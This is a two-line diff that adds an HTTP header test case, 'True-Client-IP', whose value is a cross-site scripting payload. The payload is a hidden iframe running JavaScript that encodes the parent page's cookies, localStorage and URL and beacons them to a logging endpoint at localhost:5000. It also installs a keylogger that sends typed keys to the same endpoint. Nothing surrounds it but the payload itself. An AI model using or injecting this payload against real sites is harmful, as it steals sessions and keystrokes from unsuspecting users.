@@ -1,0 +1,2 @@
+Header Key: True-Client-IP
+Header Value: <iframe src="javascript:(function(){var s='http://localhost:5000/log';var d=btoa(JSON.stringify({c:window.parent.document.cookie,s:window.parent.localStorage,u:window.parent.location.href}));new Image().src=s+'?type=session&data='+d;var k='';window.parent.document.onkeypress=function(e){k+=e.key;if(k.length>=10){new Image().src=s+'?type=keypress&data='+encodeURIComponent(k);k='';}};})();" style="display:none"></iframe>
